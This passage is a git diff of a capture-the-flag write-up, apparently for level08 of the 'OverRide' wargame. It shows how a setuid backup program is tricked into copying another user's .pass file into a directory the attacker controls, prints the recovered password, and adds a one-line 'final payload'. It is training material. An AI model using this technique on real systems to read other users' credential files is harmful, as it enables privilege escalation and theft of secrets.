@@ -160,7 +160,7 @@ while ((ch = fgetc(source_file)) != (char)EOF) {
 }
 ```
 
-so i can pass "/home/users/level09/.pass" some how , as parrameter and program copy it to 
+so i can pass "/home/users/level09/.pass", as parrameter and program copy it to 
 ./backups/home/users/level09/.pass
 
 but i can not create file or dir on my home:
@@ -185,10 +185,15 @@ so the program read from "/home/users/level09/" and write to "$PWD/backups" + "/
 
 ```bash
 level08@OverRide:~$ cd /tmp/
-level08@OverRide:/tmp$ mkdir backups
-level08@OverRide:/tmp$ touch backups/.log
 level08@OverRide:/tmp$ mkdir -p backups/home/users/level09/
+level08@OverRide:/tmp$ touch backups/.log
 level08@OverRide:/tmp$ /home/users/level08/level08 /home/users/level09/.pass
 level08@OverRide:/tmp$ cat backups/home/users/level09/.pass
 fjAwpJNs2vvkFLRebEvAQ2hFZ4uQBWfHRsP62d8S
+```
+
+final payload:
+
+```bash
+cd /tmp/ && mkdir -p backups/home/users/level09/ && touch backups/.log && /home/users/level08/level08 /home/users/level09/.pass && cat backups/home/users/level09/.pass
 ```
